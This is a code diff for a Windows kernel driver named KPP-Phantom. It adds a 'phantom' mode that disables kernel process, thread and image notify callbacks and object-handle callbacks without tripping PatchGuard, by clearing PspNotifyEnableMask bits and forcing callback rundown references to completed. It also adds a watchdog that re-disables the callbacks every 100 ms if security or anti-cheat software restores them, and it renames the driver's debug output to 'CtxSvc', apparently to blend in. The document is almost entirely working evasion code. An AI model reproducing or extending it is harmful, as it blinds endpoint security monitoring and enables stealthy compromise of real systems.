@@ -1,7 +1,7 @@
 /*
  * KPP-Phantom - hide.c
  *
- * Callback neutralization in two styles:
+ * Callback neutralization in three styles:
  *
  *   1. Pool-level pointer swap (--own / --nt)
  *      PatchGuard checksums the static notify routine arrays in ntoskrnl .data
@@ -27,6 +27,15 @@
  *      writes go through a writable MDL mapping of the code page; CR0.WP is
  *      never touched (a hypervisor guest can pin it and #GP on the write).
  *
+ *   3. Phantom mode (--phantom)
+ *      Zero code edits and zero pointer edits: clears the dynamic notify
+ *      dispatch bits in PspNotifyEnableMask and completes each OB operation
+ *      block's EX_RUNDOWN_REF (+0x38) from idle 0 to completed 1.
+ *
+ * Ghost and phantom modes start a 100 ms watchdog that re-asserts active
+ * neutralization (restored entry bytes, re-enabled mask bits, newly
+ * registered callbacks) until restore/unload stops it.
+ *
  * Invariants:
  *   - never write a NULL pointer (dispatcher calls without a NULL check)
  *   - pointer swaps stay inside a pool block; ghost writes stay in kernel
@@ -46,9 +55,34 @@ C_ASSERT(sizeof(KPP_HIDE_RESPONSE) == 20);
 C_ASSERT(sizeof(KPP_RESTORE_ONE_REQUEST) == 8);
 C_ASSERT(sizeof(KPP_HIDE_REQUEST) == 8);
 C_ASSERT(sizeof(KPP_CALLBACK_TARGET) == 40);
+C_ASSERT(sizeof(KPP_RUNTIME_RESPONSE) == 24);
 
 /* Set by KppHideInitialize: real ntoskrnl `xor eax,eax; ret` function, or 0. */
 static ULONG_PTR g_NtStub = 0;
+
+/* Phantom mode: notify dispatcher bits (image, legacy process, Ex process,
+ * legacy thread, Ex thread). PspNotifyEnableMask is a dynamic runtime
+ * bitfield updated by every notify registration and removal routine, so it
+ * is not a static KPP checksum. */
+#define KPP_NOTIFY_MASK_BITS 0x1Fu
+
+/* Self-heal watchdog: started by ghost / phantom hide. Every tick it
+ * re-asserts active neutralization so a callback blocker / AC that restores
+ * entry bytes, re-sets notify mask bits, or registers fresh callbacks is
+ * neutralized again within KPP_WATCH_INTERVAL_MS. */
+#define KPP_WATCH_INTERVAL_MS 100u
+
+static KEVENT        g_WatchStop;
+static KEVENT        g_WatchStart;
+static KMUTEX        g_WatchMutex;
+static PETHREAD      g_WatchThread = NULL;
+static volatile LONG g_WatchStopFlag = 0;
+static volatile LONG g_WatchRuns = 0;
+static KPP_CALLBACK_TARGET g_WatchTargets[KPP_TARGET_MAX];
+
+static VOID KppWatchThread(PVOID Context);
+static NTSTATUS KppWatchStart(VOID);
+static VOID KppWatchStop(VOID);
 
 /* ------------------------------------------------------------------------- */
 /* Replacement stubs                                                         */
@@ -542,15 +576,11 @@ KppGhostApplyOne(ULONG TargetKind, ULONG Table, ULONG Slot, ULONG_PTR Function,
             if (old->Kind == KPP_PATCH_KIND_ENTRY_VOID && entryKind == KPP_PATCH_KIND_ENTRY_ZERO) {
                 /* Same entry registered as void and pre-op: upgrade to the
                  * stronger zero-return image so the pre-op returns 0. */
-                ULONG64 upgraded;
-                if (head != old->Replacement) {
-                    Totals->Failed++;
-                    return STATUS_RETRY;
-                }
-                upgraded = KppGhostImage(head, entryKind);
+                ULONG64 upgraded = KppGhostImage(head, entryKind);
+                ULONG64 verify = 0;
                 if (!KppCodeCommit(Function, head, upgraded, patchLen) ||
-                    !KppCodeHead(Function, &head) || head != upgraded) {
-                    (VOID)KppCodeCommit(Function, upgraded, old->Replacement, patchLen);
+                    !KppCodeHead(Function, &verify) || verify != upgraded) {
+                    (VOID)KppCodeCommit(Function, upgraded, head, patchLen);
                     Totals->Failed++;
                     return STATUS_IO_DEVICE_ERROR;
                 }
@@ -559,8 +589,22 @@ KppGhostApplyOne(ULONG TargetKind, ULONG Table, ULONG Slot, ULONG_PTR Function,
                 Totals->Patched++;
                 return STATUS_SUCCESS;
             }
-            Totals->Failed++;
-            return STATUS_INVALID_PARAMETER;
+            /* Same kind, but the entry no longer holds our disarm image: a
+             * callback blocker restored the bytes or hooked the entry. Re-arm
+             * it in place. The record keeps the original head so an explicit
+             * restore still returns the pre-hide bytes. */
+            {
+                ULONG64 verify = 0;
+                if (!KppCodeCommit(Function, head, image, patchLen) ||
+                    !KppCodeHead(Function, &verify) || verify != image) {
+                    (VOID)KppCodeCommit(Function, image, head, patchLen);
+                    Totals->Failed++;
+                    return STATUS_IO_DEVICE_ERROR;
+                }
+                old->Replacement = image;
+                Totals->Patched++;
+                return STATUS_SUCCESS;
+            }
         }
     }
 
@@ -607,6 +651,169 @@ KppGhostApplyOne(ULONG TargetKind, ULONG Table, ULONG Slot, ULONG_PTR Function,
     return STATUS_SUCCESS;
 }
 
+/* ------------------------------------------------------------------------- */
+/* Phantom mode: zero code edits, zero pointer edits                          */
+/*                                                                            */
+/*   1. PspNotifyEnableMask is a dynamic ULONG bitfield: the registration     */
+/*      workers set a bit with `lock bts [mask], imm8` and removal clears it. */
+/*      Clearing bits 0..4 makes every notify dispatcher skip its array walk */
+/*      without touching the KPP-watched notify arrays or any callback code.  */
+/*   2. Each OB operation block carries an EX_RUNDOWN_REF at +0x38. The       */
+/*      dispatcher calls ExAcquireRundownProtection first; a completed        */
+/*      rundown (value 1) makes it skip Pre/Post with pointers, code and     */
+/*      flags untouched. We complete it with a compare-exchange ONLY from    */
+/*      the idle value 0, so no in-flight reference can be corrupted.        */
+/* ------------------------------------------------------------------------- */
+
+static BOOLEAN
+KppMaskBitsClear(volatile LONG *Mask)
+{
+    return (InterlockedCompareExchange(Mask, 0, 0) & (LONG)KPP_NOTIFY_MASK_BITS) == 0;
+}
+
+/* Caller holds g_PatchLock. */
+static NTSTATUS
+KppPhantomApplyNotifyMask(KPP_HIDE_RESPONSE *Totals)
+{
+    ULONG_PTR maskAddress = KppGetNotifyMask();
+    volatile LONG *mask;
+    LONG current;
+    ULONG existing;
+
+    if (Totals == NULL) {
+        return STATUS_INVALID_PARAMETER;
+    }
+    if (maskAddress == 0 || (maskAddress & 3u) != 0 ||
+        !KppIsKernelAddress(maskAddress) || !KppNtDataContains(maskAddress)) {
+        Totals->Failed++;
+        return STATUS_NOT_FOUND;
+    }
+    mask = (volatile LONG *)maskAddress;
+    existing = KppFindSlotByField((volatile ULONG64 *)maskAddress);
+
+    if (existing < KPP_PATCH_MAX && g_Patches[existing].Active) {
+        if (KppMaskBitsClear(mask)) {
+            Totals->Skipped++;
+            return STATUS_SUCCESS;
+        }
+        InterlockedAnd(mask, ~(LONG)KPP_NOTIFY_MASK_BITS);
+        if (KppMaskBitsClear(mask)) {
+            Totals->Patched++;
+            return STATUS_SUCCESS;
+        }
+        Totals->Failed++;
+        return STATUS_IO_DEVICE_ERROR;
+    }
+
+    if (existing == KPP_PATCH_MAX && g_PatchCount >= KPP_PATCH_MAX) {
+        Totals->Failed++;
+        return STATUS_INSUFFICIENT_RESOURCES;
+    }
+    current = InterlockedCompareExchange(mask, 0, 0);
+    InterlockedAnd(mask, ~(LONG)KPP_NOTIFY_MASK_BITS);
+    if (!KppMaskBitsClear(mask)) {
+        Totals->Failed++;
+        return STATUS_IO_DEVICE_ERROR;
+    }
+
+    if (existing == KPP_PATCH_MAX) {
+        existing = g_PatchCount++;
+    }
+    g_Patches[existing].Field = (volatile ULONG64 *)maskAddress;
+    g_Patches[existing].Original = (ULONG64)(current & (LONG)KPP_NOTIFY_MASK_BITS);
+    g_Patches[existing].Replacement = 0;
+    g_Patches[existing].Kind = KPP_PATCH_KIND_MASK_NOTIFY;
+    g_Patches[existing].Table = KPP_PATCH_TABLE_NOTIFY_MASK;
+    g_Patches[existing].Slot = 0;
+    g_Patches[existing].Active = TRUE;
+    Totals->Patched++;
+    return STATUS_SUCCESS;
+}
+
+/* Caller holds g_PatchLock. Completes one live OB op block's rundown ref. */
+static NTSTATUS
+KppPhantomCompleteRundown(ULONG_PTR Block, ULONG Slot, KPP_HIDE_RESPONSE *Totals)
+{
+    ULONG_PTR fieldAddress;
+    volatile LONG64 *field;
+    LONG64 current;
+    ULONG existing;
+
+    if (Totals == NULL || Block == 0) {
+        return STATUS_INVALID_PARAMETER;
+    }
+    fieldAddress = Block + KPP_OB_ENTRY_RUNDOWN_OFFSET;
+    field = (volatile LONG64 *)fieldAddress;
+    if (!KppValidateFieldAddress((volatile ULONG64 *)fieldAddress)) {
+        Totals->Failed++;
+        return STATUS_INVALID_ADDRESS;
+    }
+    existing = KppFindSlotByField((volatile ULONG64 *)fieldAddress);
+    current = InterlockedCompareExchange64(field, 0, 0);
+
+    if (existing < KPP_PATCH_MAX && g_Patches[existing].Active) {
+        if (current == 1) {
+            Totals->Skipped++;
+            return STATUS_SUCCESS;
+        }
+        if (current == 0 && InterlockedCompareExchange64(field, 1, 0) == 0) {
+            Totals->Patched++;
+            return STATUS_SUCCESS;
+        }
+        /* A reference is in flight; the watchdog retries next tick. */
+        Totals->Skipped++;
+        return STATUS_RETRY;
+    }
+
+    if (current == 1) {
+        /* Already completed by someone else; nothing to record or undo. */
+        Totals->Skipped++;
+        return STATUS_SUCCESS;
+    }
+    if (current != 0) {
+        Totals->Skipped++;
+        return STATUS_RETRY;
+    }
+    if (existing == KPP_PATCH_MAX && g_PatchCount >= KPP_PATCH_MAX) {
+        Totals->Failed++;
+        return STATUS_INSUFFICIENT_RESOURCES;
+    }
+    if (InterlockedCompareExchange64(field, 1, 0) != 0) {
+        Totals->Skipped++;
+        return STATUS_RETRY;
+    }
+
+    if (existing == KPP_PATCH_MAX) {
+        existing = g_PatchCount++;
+    }
+    g_Patches[existing].Field = (volatile ULONG64 *)fieldAddress;
+    g_Patches[existing].Original = 0;
+    g_Patches[existing].Replacement = 1;
+    g_Patches[existing].Kind = KPP_PATCH_KIND_OB_RUNDOWN;
+    g_Patches[existing].Table = KPP_PATCH_TABLE_OB;
+    g_Patches[existing].Slot = Slot;
+    g_Patches[existing].Active = TRUE;
+    Totals->Patched++;
+    return STATUS_SUCCESS;
+}
+
+/* Caller holds g_PatchLock. Uses g_Targets; never called from the watchdog
+ * tick (which owns g_WatchTargets under the same lock). */
+static BOOLEAN
+KppObBlockIsLive(ULONG_PTR Block)
+{
+    ULONG count;
+    ULONG i;
+
+    count = KppCollectObTargets(g_Targets, KPP_TARGET_MAX);
+    for (i = 0; i < count; i++) {
+        if (g_Targets[i].Block == Block) {
+            return TRUE;
+        }
+    }
+    return FALSE;
+}
+
 /* Validates an optional HIDE request and resolves the effective mode. */
 static NTSTATUS
 KppResolveHideMode(const KPP_HIDE_REQUEST *Request, PULONG ModeOut)
@@ -619,7 +826,8 @@ KppResolveHideMode(const KPP_HIDE_REQUEST *Request, PULONG ModeOut)
     if (Request != NULL) {
         mode = Request->Mode;
     }
-    if (mode != KPP_HIDE_MODE_OWN && mode != KPP_HIDE_MODE_NT && mode != KPP_HIDE_MODE_GHOST) {
+    if (mode != KPP_HIDE_MODE_OWN && mode != KPP_HIDE_MODE_NT &&
+        mode != KPP_HIDE_MODE_GHOST && mode != KPP_HIDE_MODE_PHANTOM) {
         return STATUS_INVALID_PARAMETER;
     }
     if (mode == KPP_HIDE_MODE_NT && g_NtStub == 0) {
@@ -650,17 +858,23 @@ KppHideInitialize(VOID)
      * Optional: HIDE in NT mode returns STATUS_NOT_FOUND without it. */
     g_NtStub = 0;
     if (KppFindNtZeroRetStub(&g_NtStub)) {
-        DbgPrint("KppPhantom: nt zero-ret stub %p\n", (PVOID)g_NtStub);
+        DbgPrint("CtxSvc: nt zero-ret stub %p\n", (PVOID)g_NtStub);
     } else {
-        DbgPrint("KppPhantom: no nt zero-ret stub found; NT mode unavailable\n");
+        DbgPrint("CtxSvc: no nt zero-ret stub found; NT mode unavailable\n");
     }
 
     RtlZeroMemory(g_Patches, sizeof(g_Patches));
     ExInitializeFastMutex(&g_PatchLock);
+    KeInitializeMutex(&g_WatchMutex, 0);
+    KeInitializeEvent(&g_WatchStop, NotificationEvent, FALSE);
+    KeInitializeEvent(&g_WatchStart, NotificationEvent, FALSE);
+    InterlockedExchange(&g_WatchStopFlag, 0);
+    InterlockedExchange(&g_WatchRuns, 0);
+    g_WatchThread = NULL;
     g_PatchCount = 0;
     g_HideReady = TRUE;
 
-    DbgPrint("KppPhantom: hide engine ready (notify stub=%p obpre=%p obpost=%p)\n",
+    DbgPrint("CtxSvc: hide engine ready (notify stub=%p obpre=%p obpost=%p)\n",
              &KppStubNotify, &KppStubObPre, &KppStubObPost);
     return STATUS_SUCCESS;
 }
@@ -687,34 +901,38 @@ KppHideNotify(const KPP_HIDE_REQUEST *Request, KPP_HIDE_RESPONSE *Response)
 
     ExAcquireFastMutex(&g_PatchLock);
 
-    count = KppCollectNotifyTargets(g_Targets, KPP_TARGET_MAX);
-    if (count == 0) {
-        DbgPrint("KppPhantom: hide notify - no targets collected\n");
-    }
+    if (mode == KPP_HIDE_MODE_PHANTOM) {
+        (VOID)KppPhantomApplyNotifyMask(Response);
+    } else {
+        count = KppCollectNotifyTargets(g_Targets, KPP_TARGET_MAX);
+        if (count == 0) {
+            DbgPrint("CtxSvc: hide notify - no targets collected\n");
+        }
 
-    for (i = 0; i < count; i++) {
-        if (mode == KPP_HIDE_MODE_GHOST) {
-            ULONG64 current = 0;
-            ULONG64 function;
+        for (i = 0; i < count; i++) {
+            if (mode == KPP_HIDE_MODE_GHOST) {
+                ULONG64 current = 0;
+                ULONG64 function;
 
-            if (!KppSafeReadU64(g_Targets[i].FunctionField, &current) || current == 0) {
-                Response->Failed++;
-                continue;
+                if (!KppSafeReadU64(g_Targets[i].FunctionField, &current) || current == 0) {
+                    Response->Failed++;
+                    continue;
+                }
+                function = KppEffectiveFunction(g_Targets[i].FunctionField, current);
+                (VOID)KppGhostApplyOne(g_Targets[i].Kind,
+                                       g_Targets[i].Table,
+                                       g_Targets[i].Slot,
+                                       (ULONG_PTR)function,
+                                       Response);
+            } else {
+                volatile ULONG64 *field = (volatile ULONG64 *)g_Targets[i].FunctionField;
+                (VOID)KppApplyOne(KPP_PATCH_KIND_NOTIFY,
+                                  g_Targets[i].Table,
+                                  g_Targets[i].Slot,
+                                  field,
+                                  KppReplacementFor(KPP_PATCH_KIND_NOTIFY, mode),
+                                  Response);
             }
-            function = KppEffectiveFunction(g_Targets[i].FunctionField, current);
-            (VOID)KppGhostApplyOne(g_Targets[i].Kind,
-                                   g_Targets[i].Table,
-                                   g_Targets[i].Slot,
-                                   (ULONG_PTR)function,
-                                   Response);
-        } else {
-            volatile ULONG64 *field = (volatile ULONG64 *)g_Targets[i].FunctionField;
-            (VOID)KppApplyOne(KPP_PATCH_KIND_NOTIFY,
-                              g_Targets[i].Table,
-                              g_Targets[i].Slot,
-                              field,
-                              KppReplacementFor(KPP_PATCH_KIND_NOTIFY, mode),
-                              Response);
         }
     }
 
@@ -722,7 +940,12 @@ KppHideNotify(const KPP_HIDE_REQUEST *Request, KPP_HIDE_RESPONSE *Response)
     KppCountActive(&Response->TotalActive);
     ExReleaseFastMutex(&g_PatchLock);
 
-    DbgPrint("KppPhantom: hide notify mode=%lu patched=%lu skipped=%lu failed=%lu active=%lu\n",
+    if ((mode == KPP_HIDE_MODE_GHOST || mode == KPP_HIDE_MODE_PHANTOM) &&
+        Response->TotalActive != 0) {
+        (VOID)KppWatchStart();
+    }
+
+    DbgPrint("CtxSvc: hide notify mode=%lu patched=%lu skipped=%lu failed=%lu active=%lu\n",
              mode, Response->Patched, Response->Skipped, Response->Failed, Response->TotalActive);
 
     /* Per-entry failures are reported in the counters; the call itself worked. */
@@ -751,34 +974,51 @@ KppHideOb(const KPP_HIDE_REQUEST *Request, KPP_HIDE_RESPONSE *Response)
 
     ExAcquireFastMutex(&g_PatchLock);
 
-    count = KppCollectObTargets(g_Targets, KPP_TARGET_MAX);
-    if (count == 0) {
-        DbgPrint("KppPhantom: hide ob - no targets collected\n");
-    }
-
-    for (i = 0; i < count; i++) {
-        if (mode == KPP_HIDE_MODE_GHOST) {
-            ULONG64 current = 0;
-            ULONG64 function;
-
-            if (!KppSafeReadU64(g_Targets[i].FunctionField, &current) || current == 0) {
-                Response->Failed++;
-                continue;
+    if (mode == KPP_HIDE_MODE_PHANTOM) {
+        count = KppCollectObTargets(g_Targets, KPP_TARGET_MAX);
+        if (count == 0) {
+            DbgPrint("CtxSvc: hide ob - no targets collected\n");
+        }
+        {
+            ULONG_PTR lastBlock = 0;
+            for (i = 0; i < count; i++) {
+                if (g_Targets[i].Block == lastBlock) {
+                    continue; /* pre and post share one operation block */
+                }
+                lastBlock = g_Targets[i].Block;
+                (VOID)KppPhantomCompleteRundown(lastBlock, g_Targets[i].Slot, Response);
             }
-            function = KppEffectiveFunction(g_Targets[i].FunctionField, current);
-            (VOID)KppGhostApplyOne(g_Targets[i].Kind,
-                                   g_Targets[i].Table,
-                                   g_Targets[i].Slot,
-                                   (ULONG_PTR)function,
-                                   Response);
-        } else {
-            volatile ULONG64 *field = (volatile ULONG64 *)g_Targets[i].FunctionField;
-            (VOID)KppApplyOne(g_Targets[i].Kind,
-                              g_Targets[i].Table,
-                              g_Targets[i].Slot,
-                              field,
-                              KppReplacementFor(g_Targets[i].Kind, mode),
-                              Response);
+        }
+    } else {
+        count = KppCollectObTargets(g_Targets, KPP_TARGET_MAX);
+        if (count == 0) {
+            DbgPrint("CtxSvc: hide ob - no targets collected\n");
+        }
+
+        for (i = 0; i < count; i++) {
+            if (mode == KPP_HIDE_MODE_GHOST) {
+                ULONG64 current = 0;
+                ULONG64 function;
+
+                if (!KppSafeReadU64(g_Targets[i].FunctionField, &current) || current == 0) {
+                    Response->Failed++;
+                    continue;
+                }
+                function = KppEffectiveFunction(g_Targets[i].FunctionField, current);
+                (VOID)KppGhostApplyOne(g_Targets[i].Kind,
+                                       g_Targets[i].Table,
+                                       g_Targets[i].Slot,
+                                       (ULONG_PTR)function,
+                                       Response);
+            } else {
+                volatile ULONG64 *field = (volatile ULONG64 *)g_Targets[i].FunctionField;
+                (VOID)KppApplyOne(g_Targets[i].Kind,
+                                  g_Targets[i].Table,
+                                  g_Targets[i].Slot,
+                                  field,
+                                  KppReplacementFor(g_Targets[i].Kind, mode),
+                                  Response);
+            }
         }
     }
 
@@ -786,7 +1026,12 @@ KppHideOb(const KPP_HIDE_REQUEST *Request, KPP_HIDE_RESPONSE *Response)
     KppCountActive(&Response->TotalActive);
     ExReleaseFastMutex(&g_PatchLock);
 
-    DbgPrint("KppPhantom: hide ob mode=%lu patched=%lu skipped=%lu failed=%lu active=%lu\n",
+    if ((mode == KPP_HIDE_MODE_GHOST || mode == KPP_HIDE_MODE_PHANTOM) &&
+        Response->TotalActive != 0) {
+        (VOID)KppWatchStart();
+    }
+
+    DbgPrint("CtxSvc: hide ob mode=%lu patched=%lu skipped=%lu failed=%lu active=%lu\n",
              mode, Response->Patched, Response->Skipped, Response->Failed, Response->TotalActive);
 
     return STATUS_SUCCESS;
@@ -829,6 +1074,43 @@ KppRestoreSlot(ULONG Index)
 
     if (Index >= g_PatchCount || !g_Patches[Index].Active) {
         return FALSE;
+    }
+    if (g_Patches[Index].Kind == KPP_PATCH_KIND_MASK_NOTIFY) {
+        ULONG_PTR maskAddress = KppGetNotifyMask();
+        volatile LONG *mask = (volatile LONG *)maskAddress;
+
+        if (maskAddress == 0 || (ULONG_PTR)g_Patches[Index].Field != maskAddress ||
+            (maskAddress & 3u) != 0 || !KppIsKernelAddress(maskAddress) ||
+            !KppNtDataContains(maskAddress)) {
+            return FALSE;
+        }
+        /* Re-enable every notify class. Bits for classes with no registered
+         * callbacks are harmless; the kernel clears them when their count
+         * reaches zero. */
+        InterlockedOr(mask, (LONG)KPP_NOTIFY_MASK_BITS);
+        if ((InterlockedCompareExchange(mask, 0, 0) & (LONG)KPP_NOTIFY_MASK_BITS) !=
+            (LONG)KPP_NOTIFY_MASK_BITS) {
+            return FALSE;
+        }
+        g_Patches[Index].Active = FALSE;
+        return TRUE;
+    }
+    if (g_Patches[Index].Kind == KPP_PATCH_KIND_OB_RUNDOWN) {
+        volatile LONG64 *field = (volatile LONG64 *)g_Patches[Index].Field;
+        ULONG_PTR block;
+
+        if (!KppValidateFieldAddress((volatile ULONG64 *)field)) {
+            return FALSE;
+        }
+        block = (ULONG_PTR)g_Patches[Index].Field - KPP_OB_ENTRY_RUNDOWN_OFFSET;
+        /* Only undo our completed state for a block that is still linked.
+         * A block that was unregistered in the meantime was freed by the
+         * kernel; touching its old address would corrupt recycled pool. */
+        if (KppObBlockIsLive(block)) {
+            (VOID)InterlockedCompareExchange64(field, 0, 1);
+        }
+        g_Patches[Index].Active = FALSE;
+        return TRUE;
     }
     if (KppPatchIsEntry(g_Patches[Index].Kind)) {
         ULONG_PTR entry = (ULONG_PTR)g_Patches[Index].Field;
@@ -880,6 +1162,7 @@ KppHideRestoreAll(KPP_HIDE_RESPONSE *Response)
     if (!g_HideReady) {
         return STATUS_UNSUCCESSFUL;
     }
+    KppWatchStop();
 
     ExAcquireFastMutex(&g_PatchLock);
     for (i = 0; i < g_PatchCount; i++) {
@@ -897,7 +1180,7 @@ KppHideRestoreAll(KPP_HIDE_RESPONSE *Response)
     KppCountActive(&Response->TotalActive);
     ExReleaseFastMutex(&g_PatchLock);
 
-    DbgPrint("KppPhantom: restore all restored=%lu failed=%lu active=%lu\n",
+    DbgPrint("CtxSvc: restore all restored=%lu failed=%lu active=%lu\n",
              restored, failed, Response->TotalActive);
     return STATUS_SUCCESS;
 }
@@ -917,6 +1200,7 @@ KppHideRestoreOne(const KPP_RESTORE_ONE_REQUEST *Request, KPP_HIDE_RESPONSE *Res
     if (Request->Index >= g_PatchCount) {
         return STATUS_INVALID_PARAMETER;
     }
+    KppWatchStop();
 
     ExAcquireFastMutex(&g_PatchLock);
     if (g_Patches[Request->Index].Active) {
@@ -944,6 +1228,8 @@ KppHideTeardown(VOID)
         return;
     }
 
+    KppWatchStop();
+
     ExAcquireFastMutex(&g_PatchLock);
     for (i = 0; i < g_PatchCount; i++) {
         if (!g_Patches[i].Active) {
@@ -966,8 +1252,266 @@ KppHideTeardown(VOID)
     }
 
     if (failed != 0) {
-        DbgPrint("KppPhantom: WARNING teardown failed to restore %lu callback pointer(s)\n", failed);
+        DbgPrint("CtxSvc: WARNING teardown failed to restore %lu patch(es)\n", failed);
     } else {
-        DbgPrint("KppPhantom: teardown restored all callback pointers\n");
+        DbgPrint("CtxSvc: teardown restored all patches\n");
     }
+}
+
+/* ------------------------------------------------------------------------- */
+/* Self-heal watchdog                                                         */
+/* ------------------------------------------------------------------------- */
+
+/* Caller holds g_PatchLock. Re-arms every live notify / OB callback entry and
+ * picks up callbacks registered after the hide call. */
+static VOID
+KppWatchGhostLocked(VOID)
+{
+    KPP_HIDE_RESPONSE totals;
+    ULONG count;
+    ULONG i;
+
+    RtlZeroMemory(&totals, sizeof(totals));
+
+    count = KppCollectNotifyTargets(g_WatchTargets, KPP_TARGET_MAX);
+    for (i = 0; i < count; i++) {
+        ULONG64 current = 0;
+        ULONG64 function;
+
+        if (!KppSafeReadU64(g_WatchTargets[i].FunctionField, &current) || current == 0) {
+            continue;
+        }
+        function = KppEffectiveFunction(g_WatchTargets[i].FunctionField, current);
+        (VOID)KppGhostApplyOne(g_WatchTargets[i].Kind,
+                               g_WatchTargets[i].Table,
+                               g_WatchTargets[i].Slot,
+                               (ULONG_PTR)function,
+                               &totals);
+    }
+
+    count = KppCollectObTargets(g_WatchTargets, KPP_TARGET_MAX);
+    for (i = 0; i < count; i++) {
+        ULONG64 current = 0;
+        ULONG64 function;
+
+        if (!KppSafeReadU64(g_WatchTargets[i].FunctionField, &current) || current == 0) {
+            continue;
+        }
+        function = KppEffectiveFunction(g_WatchTargets[i].FunctionField, current);
+        (VOID)KppGhostApplyOne(g_WatchTargets[i].Kind,
+                               g_WatchTargets[i].Table,
+                               g_WatchTargets[i].Slot,
+                               (ULONG_PTR)function,
+                               &totals);
+    }
+}
+
+/* Caller holds g_PatchLock. Re-clears PspNotifyEnableMask whenever a
+ * registration worker (or callback blocker) sets a notify class bit again. */
+static VOID
+KppWatchPhantomMaskLocked(VOID)
+{
+    ULONG_PTR maskAddress = KppGetNotifyMask();
+
+    if (maskAddress != 0 && (maskAddress & 3u) == 0 &&
+        KppIsKernelAddress(maskAddress) && KppNtDataContains(maskAddress)) {
+        volatile LONG *mask = (volatile LONG *)maskAddress;
+        if (!KppMaskBitsClear(mask)) {
+            InterlockedAnd(mask, ~(LONG)KPP_NOTIFY_MASK_BITS);
+        }
+    }
+}
+
+/* Caller holds g_PatchLock. Completes the rundown of every live OB op block,
+ * including blocks registered after hide. */
+static VOID
+KppWatchPhantomObLocked(VOID)
+{
+    KPP_HIDE_RESPONSE totals;
+    ULONG count;
+    ULONG i;
+
+    RtlZeroMemory(&totals, sizeof(totals));
+    count = KppCollectObTargets(g_WatchTargets, KPP_TARGET_MAX);
+    {
+        ULONG_PTR lastBlock = 0;
+        for (i = 0; i < count; i++) {
+            if (g_WatchTargets[i].Block == lastBlock) {
+                continue;
+            }
+            lastBlock = g_WatchTargets[i].Block;
+            (VOID)KppPhantomCompleteRundown(lastBlock, g_WatchTargets[i].Slot, &totals);
+        }
+    }
+
+    /* Retire records whose op block left the object-type list (unregistered
+     * and freed by its owner); never touch a stale pool address again. */
+    for (i = 0; i < g_PatchCount; i++) {
+        ULONG_PTR block;
+        ULONG j;
+        BOOLEAN live = FALSE;
+
+        if (!g_Patches[i].Active || g_Patches[i].Kind != KPP_PATCH_KIND_OB_RUNDOWN) {
+            continue;
+        }
+        block = (ULONG_PTR)g_Patches[i].Field - KPP_OB_ENTRY_RUNDOWN_OFFSET;
+        for (j = 0; j < count; j++) {
+            if (g_WatchTargets[j].Block == block) {
+                live = TRUE;
+                break;
+            }
+        }
+        if (!live) {
+            g_Patches[i].Active = FALSE;
+        }
+    }
+}
+
+static VOID
+KppWatchTick(VOID)
+{
+    BOOLEAN anyEntry = FALSE;
+    BOOLEAN anyMask = FALSE;
+    BOOLEAN anyRundown = FALSE;
+    ULONG i;
+
+    ExAcquireFastMutex(&g_PatchLock);
+    for (i = 0; i < g_PatchCount; i++) {
+        if (!g_Patches[i].Active) {
+            continue;
+        }
+        if (KppPatchIsEntry(g_Patches[i].Kind)) {
+            anyEntry = TRUE;
+        } else if (g_Patches[i].Kind == KPP_PATCH_KIND_MASK_NOTIFY) {
+            anyMask = TRUE;
+        } else if (g_Patches[i].Kind == KPP_PATCH_KIND_OB_RUNDOWN) {
+            anyRundown = TRUE;
+        }
+    }
+    if (anyEntry) {
+        KppWatchGhostLocked();
+    }
+    if (anyMask) {
+        KppWatchPhantomMaskLocked();
+    }
+    if (anyRundown) {
+        KppWatchPhantomObLocked();
+    }
+    ExReleaseFastMutex(&g_PatchLock);
+    InterlockedIncrement(&g_WatchRuns);
+}
+
+static VOID
+KppWatchThread(PVOID Context)
+{
+    LARGE_INTEGER interval;
+
+    UNREFERENCED_PARAMETER(Context);
+    KeSetEvent(&g_WatchStart, IO_NO_INCREMENT, FALSE);
+    interval.QuadPart = -10000LL * KPP_WATCH_INTERVAL_MS;
+
+    for (;;) {
+        NTSTATUS status = KeWaitForSingleObject(&g_WatchStop, Executive, KernelMode,
+                                                FALSE, &interval);
+        if (status != STATUS_TIMEOUT || g_WatchStopFlag != 0) {
+            break;
+        }
+        KppWatchTick();
+    }
+    PsTerminateSystemThread(STATUS_SUCCESS);
+}
+
+static NTSTATUS
+KppWatchStart(VOID)
+{
+    HANDLE threadHandle = NULL;
+    NTSTATUS status;
+
+    KeWaitForSingleObject(&g_WatchMutex, Executive, KernelMode, FALSE, NULL);
+    if (g_WatchThread != NULL) {
+        KeReleaseMutex(&g_WatchMutex, FALSE);
+        return STATUS_SUCCESS;
+    }
+
+    KeClearEvent(&g_WatchStop);
+    KeInitializeEvent(&g_WatchStart, NotificationEvent, FALSE);
+    InterlockedExchange(&g_WatchStopFlag, 0);
+
+    status = PsCreateSystemThread(&threadHandle, THREAD_ALL_ACCESS, NULL, NULL, NULL,
+                                  KppWatchThread, NULL);
+    if (!NT_SUCCESS(status)) {
+        KeReleaseMutex(&g_WatchMutex, FALSE);
+        return status;
+    }
+    status = ObReferenceObjectByHandle(threadHandle, THREAD_ALL_ACCESS, *PsThreadType,
+                                       KernelMode, (PVOID *)&g_WatchThread, NULL);
+    (VOID)ZwClose(threadHandle);
+    if (!NT_SUCCESS(status)) {
+        g_WatchThread = NULL;
+        KeReleaseMutex(&g_WatchMutex, FALSE);
+        return status;
+    }
+    KeReleaseMutex(&g_WatchMutex, FALSE);
+
+    KeWaitForSingleObject(&g_WatchStart, Executive, KernelMode, FALSE, NULL);
+    return STATUS_SUCCESS;
+}
+
+static VOID
+KppWatchStop(VOID)
+{
+    PETHREAD thread;
+
+    KeWaitForSingleObject(&g_WatchMutex, Executive, KernelMode, FALSE, NULL);
+    thread = g_WatchThread;
+    g_WatchThread = NULL;
+    if (thread != NULL) {
+        InterlockedExchange(&g_WatchStopFlag, 1);
+        KeSetEvent(&g_WatchStop, IO_NO_INCREMENT, FALSE);
+    }
+    KeReleaseMutex(&g_WatchMutex, FALSE);
+
+    if (thread != NULL) {
+        KeWaitForSingleObject(thread, Executive, KernelMode, FALSE, NULL);
+        ObDereferenceObject(thread);
+    }
+}
+
+VOID
+KppHideFillRuntimeStatus(KPP_RUNTIME_RESPONSE *Response)
+{
+    ULONG i;
+    ULONG maskActive = 0;
+    ULONG_PTR maskAddress;
+    ULONG maskValue = 0;
+
+    if (Response == NULL) {
+        return;
+    }
+    maskAddress = KppGetNotifyMask();
+    if (maskAddress != 0 && (maskAddress & 3u) == 0 &&
+        KppIsKernelAddress(maskAddress) && KppNtDataContains(maskAddress)) {
+        maskValue = (ULONG)InterlockedCompareExchange((volatile LONG *)maskAddress, 0, 0);
+        Response->Flags |= KPP_RUNTIME_FLAG_MASK_RESOLVED;
+    }
+
